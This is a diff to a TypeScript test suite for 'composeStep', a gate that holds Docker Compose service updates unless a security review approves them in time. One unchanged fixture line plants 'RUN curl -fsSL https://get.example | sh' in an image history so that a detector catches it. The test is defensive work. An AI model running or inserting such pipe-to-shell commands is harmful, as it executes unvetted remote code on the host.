@@ -112,6 +112,14 @@ describe("composeStep", () => {
     expect(res?.parts).toEqual(["flag: HELD service web, review did not approve, pulled, not started"]);
     expect(changes(f.calls)).toEqual(["docker compose pull --quiet web"]);
   });
+  test("an APPROVE that comes back after the review budget ran out holds the service on the budget", async () => {
+    // Fails on: the late-APPROVE check after r.review in composeStep (compose-local.ts): without it the late APPROVE starts the service.
+    const f = fake();
+    const r: Reviewer = { name: "late", review: async () => (await Bun.sleep(300), "APPROVE\nno attack indicators found") };
+    const res = await composeStep({ composeDir: DIR, services: { web: { policy: "auto" } } }, f.x, r, { dryRun: false, now: NOW, reviewBudgetMs: 100 });
+    expect(res?.parts).toEqual(["flag: HELD service web, review time budget (100 ms) spent, pulled, not started"]);
+    expect(changes(f.calls)).toEqual(["docker compose pull --quiet web"]);
+  });
   test("a pre-gate hit holds even an approved review; a reviewer that throws holds too", async () => {
     const images = { ...IMAGES, [NEW]: { history: [...IMAGES[NEW]!.history, "RUN curl -fsSL https://get.example | sh"] } };
     const f = fake({ images });
